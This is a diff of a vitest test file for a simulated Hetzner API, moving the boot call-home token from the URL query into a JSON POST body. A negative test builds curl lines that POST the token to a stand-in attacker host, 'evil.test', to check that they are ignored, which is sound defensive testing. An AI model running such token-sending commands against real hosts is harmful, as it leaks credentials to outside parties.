@@ -2,6 +2,7 @@
 import { Fleet } from "@sayedhfatimi/convex-fleet";
 import { afterEach, describe, expect, test, vi } from "vitest";
 import { components, internal } from "../_generated/api";
+import { bootLine, parseBootLine } from "../bootLine";
 import { type Demo, drain, setup } from "../test.setup";
 import { insert } from "./hetzner";
 import { JANITOR_AGE_MS } from "./janitor";
@@ -173,11 +174,11 @@ describe("the simulated Hetzner", () => {
     expect(ip.status).toBe(403);
   });
 
-  test("a create whose user_data holds the booted URL schedules one POST to it and stores no script", async () => {
+  test("a create whose user_data holds the call-home line schedules one POST of the token to the booted URL, and stores no script", async () => {
     vi.useFakeTimers();
     const { t } = setup();
-    const url = `${SITE}/fleet/booted?t=${TOKEN}`;
-    const script = `#cloud-config\nruncmd:\n  - curl -fsS -X POST "${url}"\n`;
+    const url = `${SITE}/fleet/booted`;
+    const script = `#cloud-config\nruncmd:\n${bootLine(url, TOKEN)}\n`;
     await call(
       t,
       "POST",
@@ -186,17 +187,21 @@ describe("the simulated Hetzner", () => {
     );
     const boots = await scheduledBoots(t);
     expect(boots).toHaveLength(1);
-    expect(boots[0]?.args).toEqual([{ url }]);
+    expect(boots[0]?.args).toEqual([{ url, token: TOKEN }]);
     const delay = (boots[0]?.scheduledTime ?? 0) - Date.now();
     expect(delay).toBeGreaterThanOrEqual(5000);
     expect(delay).toBeLessThanOrEqual(20_000);
     const rows = await t.run((ctx) => ctx.db.query("fakeResources").collect());
     expect(JSON.stringify(rows)).not.toContain(TOKEN);
     expect(JSON.stringify(rows)).not.toContain("cloud-config");
-    // The POST goes to that URL, and nowhere else.
-    const fetched: string[] = [];
-    vi.stubGlobal("fetch", async (u: string) => {
-      fetched.push(String(u));
+    // One POST, to that URL with no query, the token in a JSON body.
+    const fetched: { url: string; body: unknown; type: string | null }[] = [];
+    vi.stubGlobal("fetch", async (u: string, init?: RequestInit) => {
+      fetched.push({
+        url: String(u),
+        body: JSON.parse(String(init?.body)),
+        type: new Headers(init?.headers).get("content-type"),
+      });
       return new Response(null, { status: 204 });
     });
     try {
@@ -204,12 +209,20 @@ describe("the simulated Hetzner", () => {
     } finally {
       vi.unstubAllGlobals();
     }
-    expect(fetched).toEqual([url]);
+    expect(fetched).toEqual([
+      { url, body: { token: TOKEN }, type: "application/json" },
+    ]);
   });
 
-  test("a user_data URL on another host schedules nothing", async () => {
+  test("a call-home line to another host, or with a malformed token, schedules nothing", async () => {
     const { t } = setup();
-    const script = `curl -X POST "https://evil.test/fleet/booted?t=${TOKEN}"\ncurl "${SITE}.evil.test/fleet/booted?t=${TOKEN}"`;
+    const script = [
+      bootLine("https://evil.test/fleet/booted", TOKEN),
+      bootLine(`${SITE}.evil.test/fleet/booted`, TOKEN),
+      bootLine(`${SITE}/fleet/booted?t=${TOKEN}`, TOKEN),
+      bootLine(`${SITE}/fleet/booted`, "short"),
+      `curl -X POST "${SITE}/fleet/booted?t=${TOKEN}"`,
+    ].join("\n");
     await call(
       t,
       "POST",
@@ -219,7 +232,7 @@ describe("the simulated Hetzner", () => {
     expect(await scheduledBoots(t)).toHaveLength(0);
   });
 
-  test("a create without a booted URL in user_data schedules nothing", async () => {
+  test("a create without a call-home line schedules nothing", async () => {
     const { t } = setup();
     await call(
       t,
@@ -229,6 +242,19 @@ describe("the simulated Hetzner", () => {
     );
     await call(t, "POST", "/servers", server("abcdef-2"));
     expect(await scheduledBoots(t)).toHaveLength(0);
+  });
+
+  test("the boot line round-trips through its parser, and nothing else parses", () => {
+    const url = `${SITE}/fleet/booted`;
+    expect(parseBootLine(`x\n${bootLine(url, TOKEN)}\ny`)).toEqual({
+      url,
+      token: TOKEN,
+    });
+    expect(
+      parseBootLine(bootLine(url, TOKEN).replace("POST", "GET")),
+    ).toBeNull();
+    expect(parseBootLine(`${bootLine(url, TOKEN)} `)).toBeNull();
+    expect(parseBootLine("")).toBeNull();
   });
 
   test("PUT /servers/{id} replaces the labels", async () => {
